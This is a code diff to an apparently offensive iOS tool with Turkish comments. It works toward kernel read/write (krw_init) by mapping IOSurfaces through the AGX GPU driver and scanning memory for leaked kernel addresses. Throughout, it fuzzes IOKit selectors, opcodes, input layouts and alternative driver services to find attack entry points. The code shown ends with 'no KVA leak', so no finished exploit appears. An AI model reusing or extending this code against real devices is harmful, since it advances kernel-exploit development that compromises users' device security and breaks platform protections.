@@ -86,36 +86,24 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSString *build_custom_surface_xml(int width,
-                                          int height,
-                                          int bpe,
-                                          uint32_t pixFmt,
-                                          int slices,
-                                          int bpr,
-                                          int planeSz,
-                                          int allocSz,
-                                          BOOL globalFlag) {
-    NSString *globalXml = globalFlag ? @"<key>IOSurfaceIsGlobal</key><true/>" : @"";
-    return [NSString stringWithFormat:
-           @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+static NSString *build_base_xml(void) {
+    return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-           "<plist version=\"1.0\"><dict>%@"
-           "<key>IOSurfaceWidth</key><integer>%d</integer>"
-           "<key>IOSurfaceHeight</key><integer>%d</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>%d</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>%u</integer>"
-           "<key>IOSurfaceAllocSize</key><integer>%d</integer>"
-           "<key>IOSurfaceSliceCount</key><integer>%d</integer>"
+           "<plist version=\"1.0\"><dict>"
+           "<key>IOSurfaceWidth</key><integer>64</integer>"
+           "<key>IOSurfaceHeight</key><integer>64</integer>"
+           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+           "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
+           "<key>IOSurfaceSliceCount</key><integer>4</integer>"
            "<key>IOSurfacePlaneInfo</key><array><dict>"
-           "<key>IOSurfacePlaneWidth</key><integer>%d</integer>"
-           "<key>IOSurfacePlaneHeight</key><integer>%d</integer>"
-           "<key>IOSurfacePlaneBytesPerElement</key><integer>%d</integer>"
-           "<key>IOSurfacePlaneBytesPerRow</key><integer>%d</integer>"
-           "<key>IOSurfacePlaneSize</key><integer>%d</integer>"
-           "</dict></array></dict></plist>\n",
-           globalXml, width, height, bpe, pixFmt, allocSz, slices,
-           width, height, bpe, bpr, planeSz];
+           "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
+           "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
+           "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
+           "<key>IOSurfacePlaneBytesPerRow</key><integer>256</integer>"
+           "<key>IOSurfacePlaneSize</key><integer>16384</integer>"
+           "</dict></array></dict></plist>\n";
 }
 
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
@@ -155,13 +143,10 @@ static io_service_t find_agx_service(const char **out_name) {
     return 0;
 }
 
-static uint64_t agx_map_custom(uint32_t sid,
-                               uint32_t openType,
-                               uint32_t selector,
-                               uint32_t opCode,
-                               io_connect_t *out_ac,
-                               uint64_t *out_span,
-                               kern_return_t *out_kr) {
+static uint64_t agx_map_sid(uint32_t sid,
+                            io_connect_t *out_ac,
+                            uint64_t *out_span,
+                            kern_return_t *out_kr) {
     if (out_ac) *out_ac = 0;
     if (out_span) *out_span = 0;
     if (out_kr) *out_kr = KERN_FAILURE;
@@ -171,7 +156,7 @@ static uint64_t agx_map_custom(uint32_t sid,
     if (!agx) return 0;
 
     io_connect_t ac = 0;
-    kern_return_t kr = IOServiceOpen(agx, mach_task_self(), openType, &ac);
+    kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
     IOObjectRelease(agx);
     if (kr != KERN_SUCCESS) {
         if (out_kr) *out_kr = kr;
@@ -187,11 +172,11 @@ static uint64_t agx_map_custom(uint32_t sid,
         return 0;
     }
 
-    *(uint32_t *)(in + 0x00) = opCode;
+    *(uint32_t *)(in + 0x00) = 0x82;
     *(uint32_t *)(in + 0x38) = sid;
 
     size_t osz = 0x1000;
-    kr = IOConnectCallMethod(ac, selector, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
+    kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
     uint64_t ga = *(uint64_t *)(out_buf + 0x00);
     uint64_t sp = *(uint64_t *)(out_buf + 0x28);
 
@@ -268,86 +253,11 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-static void scan_wide_deltas(id<MTLBuffer> buf,
-                             size_t alloc,
-                             const char *tag,
-                             uint64_t gpuVa,
-                             uint64_t *outKva) {
-    int64_t safeEnd = (int64_t)(alloc & ~0x7ULL);
-    if (safeEnd <= 0) return;
-
-    struct {
-        int64_t start;
-        int64_t end;
-        int64_t step;
-        const char *name;
-    } windows[] = {
-        { 0x00000, safeEnd < 0x10000 ? safeEnd : 0x10000, 0x80,  "w_00_10k" },
-        { 0x18000, safeEnd < 0x180c0 ? safeEnd : 0x180c0, 0x8,   "w_18k_ex" },
-        { 0x37fe0, safeEnd < 0x38040 ? safeEnd : 0x38040, 0x8,   "w_38k_ex" },
-        { 0x38040, safeEnd,                              0x200, "w_38k_hi" },
-    };
-
-    for (size_t w = 0; w < sizeof(windows) / sizeof(windows[0]); w++) {
-        if (windows[w].start >= windows[w].end) continue;
-        uint64_t nz = 0;
-        for (int64_t d = windows[w].start; d < windows[w].end; d += windows[w].step) {
-            bool ok = false;
-            uint64_t val = raw_gpu_read64_on_buf(buf, d, &ok);
-            if (!ok) break;
-
-            if (val != 0) {
-                nz++;
-                if (nz <= 8) {
-                    observer_log(@"[%s:%s] NZ d=0x%llx val=0x%llx lo=0x%x hi=0x%x",
-                                 tag, windows[w].name, (uint64_t)d, val,
-                                 (uint32_t)(val & 0xFFFFFFFFULL),
-                                 (uint32_t)(val >> 32));
-                }
-            }
-
-            uint64_t untagged = val | 0xFFFF000000000000ULL;
-            if (outKva && *outKva == 0 &&
-                (val & 0xFF00000000000000ULL) != 0 &&
-                (untagged >= 0xFFFFFFE000000000ULL) &&
-                (untagged < 0xFFFFFFFFFFFF0000ULL) &&
-                ((untagged & 0x7ULL) == 0)) {
-                uint64_t cand = untagged - (uint64_t)d;
-                observer_log(@"[%s:%s] KVA ADAYI! d=0x%llx val=0x%llx base=0x%llx (gpuVa=0x%llx)",
-                             tag, windows[w].name, (uint64_t)d, val, cand, gpuVa);
-                *outKva = cand;
-            }
-        }
-        if (nz > 0) {
-            observer_log(@"[%s:%s] bitti nz=%llu", tag, windows[w].name, nz);
-        }
-    }
-}
-
-static void probe_all_entry_gates(io_connect_t surfConn, uint32_t sid) {
-    uint32_t surfHits = 0;
-    for (uint32_t s = 1; s <= 24; s++) {
-        uint64_t inSc[2] = { (uint64_t)sid, 1 };
-        uint64_t outSc[4] = { 0 };
-        uint32_t outScCnt = 4;
-        uint8_t inSt[0x40] = { 0 };
-        uint8_t outSt[0x80] = { 0 };
-        size_t outStSz = sizeof(outSt);
-
-        *(uint32_t *)(inSt + 0x00) = sid;
-        kern_return_t kr = IOConnectCallMethod(surfConn, s, inSc, 2, inSt, sizeof(inSt),
-                                               outSc, &outScCnt, outSt, &outStSz);
-        if (kr != kIOReturnUnsupported && kr != kIOReturnBadArgument) {
-            surfHits++;
-            if (surfHits <= 10) {
-                observer_log(@"[Gate/Surf] sel=%u kr=0x%x sc0=0x%llx o0=0x%llx",
-                             s, kr, outSc[0], *(uint64_t *)(outSt + 0x00));
-            }
-        }
-    }
-
+/* 1) AGX hattındaki son kalan openType + giriş boyutu/ofset varyantları */
+static void probe_agx_remaining_variants(uint32_t sid) {
     const char *svcName = "none";
-    for (uint32_t openType = 0; openType <= 5; openType++) {
+
+    for (uint32_t openType = 0; openType <= 4; openType++) {
         io_service_t agx = find_agx_service(&svcName);
         if (!agx) break;
 
@@ -356,89 +266,95 @@ static void probe_all_entry_gates(io_connect_t surfConn, uint32_t sid) {
         IOObjectRelease(agx);
         if (openKr != KERN_SUCCESS || ac == 0) continue;
 
-        uint32_t hits = 0;
-        for (uint32_t sel = 0; sel <= 24; sel++) {
-            uint8_t in[0x100] = { 0 };
-            uint8_t out[0x200] = { 0 };
-            *(uint32_t *)(in + 0x00) = 0x82;
-            *(uint32_t *)(in + 0x38) = sid;
+        uint8_t in[0x100] = { 0 };
+        uint8_t out[0x200] = { 0 };
+        *(uint32_t *)(in + 0x00) = 0x82;
+        *(uint32_t *)(in + 0x38) = sid;
+        size_t outSz = sizeof(out);
 
-            uint64_t inSc[2] = { (uint64_t)sid, 0 };
-            uint64_t outSc[4] = { 0 };
-            uint32_t outScCnt = 4;
-            size_t outSz = sizeof(out);
-
-            kern_return_t kr = IOConnectCallMethod(ac, sel, inSc, 2, in, sizeof(in),
-                                                   outSc, &outScCnt, out, &outSz);
-            if (kr != kIOReturnUnsupported && kr != kIOReturnBadArgument) {
-                hits++;
-                if (hits <= 8) {
-                    observer_log(@"[Gate/AGX] svc=%s t=%u sel=%u kr=0x%x sc0=0x%llx o0=0x%llx",
-                                 svcName, openType, sel, kr, outSc[0], *(uint64_t *)(out + 0x00));
-                }
-            }
+        kern_return_t kr = IOConnectCallMethod(ac, 8, NULL, 0, in, sizeof(in),
+                                               NULL, NULL, out, &outSz);
+        uint64_t ga = *(uint64_t *)(out + 0x00);
+        uint64_t sp = *(uint64_t *)(out + 0x28);
+        if (kr != kIOReturnUnsupported || ga != 0) {
+            observer_log(@"[AgxLastType] t=%u kr=0x%x ga=0x%llx sp=0x%llx",
+                         openType, kr, ga, sp);
         }
         IOServiceClose(ac);
     }
 
-    uint32_t opHits = 0;
-    for (uint32_t op = 0x00; op <= 0xff; op++) {
-        if (op == 0x82) continue;
-        io_connect_t ac = 0;
-        uint64_t sp = 0;
-        kern_return_t kr = KERN_FAILURE;
-        uint64_t ga = agx_map_custom(sid, 1, 8, op, &ac, &sp, &kr);
-        if (ac) IOServiceClose(ac);
-        if (kr != kIOReturnUnsupported && kr != kIOReturnBadArgument && kr != kIOReturnNotPermitted) {
-            opHits++;
-            if (opHits <= 10) {
-                observer_log(@"[Gate/AgxOpScan] op=0x%02x kr=0x%x ga=0x%llx sp=0x%llx",
-                             op, kr, ga, sp);
+    const size_t inSizes[] = { 0x80, 0x100, 0x200, 0x400 };
+    const size_t sidOffsets[] = { 0x30, 0x38, 0x40, 0x48 };
+
+    for (size_t sIdx = 0; sIdx < sizeof(inSizes) / sizeof(inSizes[0]); sIdx++) {
+        for (size_t oIdx = 0; oIdx < sizeof(sidOffsets) / sizeof(sidOffsets[0]); oIdx++) {
+            io_service_t agx = find_agx_service(&svcName);
+            if (!agx) break;
+
+            io_connect_t ac = 0;
+            kern_return_t openKr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
+            IOObjectRelease(agx);
+            if (openKr != KERN_SUCCESS || ac == 0) continue;
+
+            size_t isz = inSizes[sIdx];
+            size_t soff = sidOffsets[oIdx];
+            uint8_t *in = calloc(1, isz);
+            uint8_t *out = calloc(1, 0x200);
+            if (in && out && soff + sizeof(uint32_t) <= isz) {
+                *(uint32_t *)(in + 0x00) = 0x82;
+                *(uint32_t *)(in + soff) = sid;
+                size_t osz = 0x200;
+                kern_return_t kr = IOConnectCallMethod(ac, 8, NULL, 0, in, isz,
+                                                       NULL, NULL, out, &osz);
+                uint64_t ga = *(uint64_t *)(out + 0x00);
+                if (kr != KERN_SUCCESS || ga != 0x1500000000ULL) {
+                    observer_log(@"[AgxLastLayout] sz=0x%zx off=0x%zx kr=0x%x ga=0x%llx",
+                                 isz, soff, kr, ga);
+                }
             }
+            free(in);
+            free(out);
+            IOServiceClose(ac);
         }
     }
+}
 
-    const char *otherClasses[] = {
-        "AppleJPEGDriver",
-        "IOMobileFramebuffer",
-        "IOMobileFramebufferAP",
+/* 2) Alternatif servis seçicileri ve IORegistry özellik kontrolü */
+static void probe_alternative_surfaces_and_registry(uint32_t sid) {
+    const char *altClasses[] = {
         "IOSurfaceAccelerator",
         "AppleAVE2Driver",
         "AppleH11ANEInterface"
     };
-    for (size_t i = 0; i < sizeof(otherClasses) / sizeof(otherClasses[0]); i++) {
-        io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(otherClasses[i]));
+
+    for (size_t i = 0; i < sizeof(altClasses) / sizeof(altClasses[0]); i++) {
+        io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(altClasses[i]));
         if (!s) continue;
+
         io_connect_t c = 0;
         kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
-        IOObjectRelease(s);
         if (okr == KERN_SUCCESS && c != 0) {
-            uint64_t inSc[1] = { (uint64_t)sid };
-            uint64_t outSc[2] = { 0 };
-            uint32_t outScCnt = 2;
-            kern_return_t kr0 = IOConnectCallMethod(c, 0, inSc, 1, &sid, sizeof(sid),
-                                                    outSc, &outScCnt, NULL, NULL);
-            observer_log(@"[Gate/IOKit] cls=%s open=ok sel0_kr=0x%x sc0=0x%llx",
-                         otherClasses[i], kr0, outSc[0]);
+            for (uint32_t sel = 0; sel <= 8; sel++) {
+                uint64_t inSc[1] = { (uint64_t)sid };
+                uint64_t outSc[2] = { 0 };
+                uint32_t outScCnt = 2;
+                kern_return_t kr = IOConnectCallMethod(c, sel, inSc, 1, &sid, sizeof(sid),
+                                                       outSc, &outScCnt, NULL, NULL);
+                if (kr != kIOReturnUnsupported && kr != kIOReturnBadArgument) {
+                    observer_log(@"[AltSvc] cls=%s sel=%u kr=0x%x sc0=0x%llx",
+                                 altClasses[i], sel, kr, outSc[0]);
+                }
+            }
             IOServiceClose(c);
         }
-    }
 
-    const char *machNames[] = {
-        "com.apple.iohideventsystem",
-        "com.apple.backboard.hid.services",
-        "com.apple.mobilegestalt.xpc",
-        "com.apple.cfprefsd.daemon",
-        "com.apple.coreservices.appleevents",
-        "com.apple.usernotifications.usernotificationservice"
-    };
-    for (size_t i = 0; i < sizeof(machNames) / sizeof(machNames[0]); i++) {
-        mach_port_t mp = MACH_PORT_NULL;
-        kern_return_t bkr = bootstrap_look_up(bootstrap_port, machNames[i], &mp);
-        if (bkr == KERN_SUCCESS && mp != MACH_PORT_NULL) {
-            observer_log(@"[Gate/Mach] name=%s port=0x%x", machNames[i], mp);
-            mach_port_deallocate(mach_task_self(), mp);
+        CFMutableDictionaryRef props = NULL;
+        if (IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
+            observer_log(@"[IORegProp] cls=%s propCount=%ld",
+                         altClasses[i], (long)CFDictionaryGetCount(props));
+            CFRelease(props);
         }
+        IOObjectRelease(s);
     }
 }
 
@@ -488,77 +404,44 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    const struct {
-        const char *tag;
-        int w, h, bpe;
-        uint32_t fmt;
-        int sl, bpr, psz, alloc;
-        BOOL global;
-    } variants[] = {
-        { "V1_base64",  64,  64, 4, 1111970369U, 4, 256, 16384, 0x10000, NO  },
-        { "V2_global",  64,  64, 4, 1111970369U, 4, 256, 16384, 0x10000, YES },
-        { "V3_bpe8",    64,  64, 8, 1111970369U, 4, 512, 32768, 0x20000, NO  },
-        { "V4_big1m",  256, 256, 4, 1111970369U, 4, 1024, 262144, 0x100000, NO },
-    };
-
-    uint64_t observedKva = 0;
-
-    for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
-        NSString *xml = build_custom_surface_xml(variants[i].w,
-                                                 variants[i].h,
-                                                 variants[i].bpe,
-                                                 variants[i].fmt,
-                                                 variants[i].sl,
-                                                 variants[i].bpr,
-                                                 variants[i].psz,
-                                                 variants[i].alloc,
-                                                 variants[i].global);
-        uint32_t sid = create_surface(gConn, xml, &surfKr);
-        if (!sid) {
-            observer_log(@"%s -> sid=0 kr=0x%x", variants[i].tag, surfKr);
-            continue;
-        }
-
-        IOSurfaceRef surf = IOSurfaceLookup(sid);
-        if (!surf) continue;
-
-        void *base = IOSurfaceGetBaseAddress(surf);
-        size_t alloc = IOSurfaceGetAllocSize(surf);
-        id<MTLBuffer> buf = [gDev newBufferWithBytesNoCopy:base
-                                                   length:alloc
-                                                  options:MTLResourceStorageModeShared
-                                              deallocator:nil];
-
-        io_connect_t ac = 0;
-        uint64_t span = 0;
-        kern_return_t mapKr = KERN_FAILURE;
-        uint64_t ga = agx_map_custom(sid, 1, 8, 0x82, &ac, &span, &mapKr);
-        observer_log(@"%s sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
-                     variants[i].tag, sid, alloc, ga, span, mapKr);
-
-        if (ga != 0 && ac != 0 && buf != nil) {
-            scan_wide_deltas(buf, alloc, variants[i].tag, ga, &observedKva);
-            if (i == 0) {
-                probe_all_entry_gates(gConn, sid);
-            }
-        }
-
-        if (gSurf) CFRelease(gSurf);
-        if (gAgxConn) IOServiceClose(gAgxConn);
-        gSurf = surf;
-        gF1Sid = sid;
-        gF1Buf = buf;
-        gAgxConn = ac;
-        gRawGpuVa = ga;
-        gAgxSpan = span;
-        gAgxVa = ga;
-
-        if (verify_kernel_va_range(observedKva)) {
-            gKernelBase = observedKva;
-            gAgxVa = observedKva;
-            return KRW_SUCCESS;
-        }
+    uint32_t sid = create_surface(gConn, build_base_xml(), &surfKr);
+    if (!sid) {
+        observer_log(@"Yüzey oluşturulamadı: kr=0x%x", surfKr);
+        return KRW_ERR_SURFACE_CREATE;
     }
+
+    IOSurfaceRef surf = IOSurfaceLookup(sid);
+    if (!surf) {
+        observer_log(@"IOSurfaceLookup(%u) başarısız.", sid);
+        return KRW_ERR_SURFACE_CREATE;
+    }
+
+    void *base = IOSurfaceGetBaseAddress(surf);
+    size_t alloc = IOSurfaceGetAllocSize(surf);
+    id<MTLBuffer> buf = [gDev newBufferWithBytesNoCopy:base
+                                               length:alloc
+                                              options:MTLResourceStorageModeShared
+                                          deallocator:nil];
+
+    io_connect_t ac = 0;
+    uint64_t span = 0;
+    kern_return_t mapKr = KERN_FAILURE;
+    uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKr);
+    observer_log(@"Son tarama yüzeyi sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
+                 sid, alloc, ga, span, mapKr);
+
+    probe_agx_remaining_variants(sid);
+    probe_alternative_surfaces_and_registry(sid);
+
+    if (gSurf) CFRelease(gSurf);
+    if (gAgxConn) IOServiceClose(gAgxConn);
+    gSurf = surf;
+    gF1Sid = sid;
+    gF1Buf = buf;
+    gAgxConn = ac;
+    gRawGpuVa = ga;
+    gAgxSpan = span;
+    gAgxVa = ga;
 
     return KRW_ERR_NO_KVA_LEAK;
 }
